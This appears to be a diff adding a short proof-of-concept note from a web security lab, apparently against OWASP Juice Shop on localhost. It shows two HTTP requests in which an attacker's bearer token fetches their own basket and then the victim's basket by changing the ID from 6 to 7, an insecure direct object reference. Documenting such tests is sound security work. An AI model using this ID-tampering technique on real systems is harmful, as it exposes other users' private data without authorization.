@@ -1,0 +1,11 @@
+# Logged in as attacker (victima_1046@test.local), attacker's own basket id = 6, victim's = 7
+
+## Request BEFORE (unchanged - attacker's own basket)
+GET /rest/basket/6 HTTP/1.1
+Host: 127.0.0.1:3000
+Authorization: Bearer <attacker token>
+
+## Request AFTER (the only change: basket id 6 -> 7)
+GET /rest/basket/7 HTTP/1.1
+Host: 127.0.0.1:3000
+Authorization: Bearer <attacker token>
